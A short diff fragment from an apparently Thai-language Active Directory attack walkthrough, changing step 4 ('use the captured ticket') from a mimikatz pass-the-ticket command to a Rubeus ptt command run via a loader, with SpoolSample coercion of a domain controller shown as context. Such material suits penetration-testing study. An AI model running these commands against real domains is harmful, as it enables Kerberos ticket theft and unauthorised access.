@@ -52,7 +52,7 @@ SpoolSample.exe DC01 ATTACKER-PC
 **ขั้นที่ 4: เอาตั๋วที่ดักได้มาใช้**
 
 ```powershell
-mimikatz # kerberos::ptt [ticket_ที่ดักได้].kirbi
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args ptt /ticket:
 ```
 
 ## ✅ ผลลัพธ์ที่ได้ (What You Get)
